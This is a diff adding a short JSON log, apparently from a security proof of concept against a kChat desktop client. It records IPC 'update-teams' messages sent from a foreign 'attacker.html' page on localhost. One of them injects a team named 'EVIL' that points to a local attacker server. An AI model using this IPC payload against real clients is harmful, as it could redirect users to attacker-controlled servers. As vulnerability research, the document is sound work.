@@ -1,0 +1,13 @@
+{
+  "foreign": {
+    "origin": "http://127.0.0.1:4312",
+    "probe": {
+      "origin": "http://127.0.0.1:4312"
+    }
+  },
+  "events": [
+    "RECV update-teams ARG=[{\"name\":\"EVIL\",\"url\":\"http://127.0.0.1:9999/\",\"order\":0,\"tabs\":[{\"name\":\"TAB_MESSAGING\",\"order\":0,\"isOpen\":true}],\"teamInfo\":{\"display_name\":\"EVIL\",\"url\":\"http://127.0.0.1:9999/\"}}] {\"origin\":\"http://127.0.0.1:4312\",\"frameUrl\":\"http://127.0.0.1:4312/attacker.html\"}",
+    "RECV update-teams ARG=[{\"name\":\".\",\"url\":\"https://kchat.infomaniak.com\",\"order\":0,\"tabs\":[{\"name\":\"TAB_MESSAGING\",\"order\":0,\"isOpen\":true}]}] {\"origin\":\"http://127.0.0.1:4312\",\"frameUrl\":\"http://127.0.0.1:4312/attacker.html\"}",
+    "FOREIGN {\"origin\":\"http://127.0.0.1:4312\",\"probe\":{\"origin\":\"http://127.0.0.1:4312\"}}"
+  ]
+}
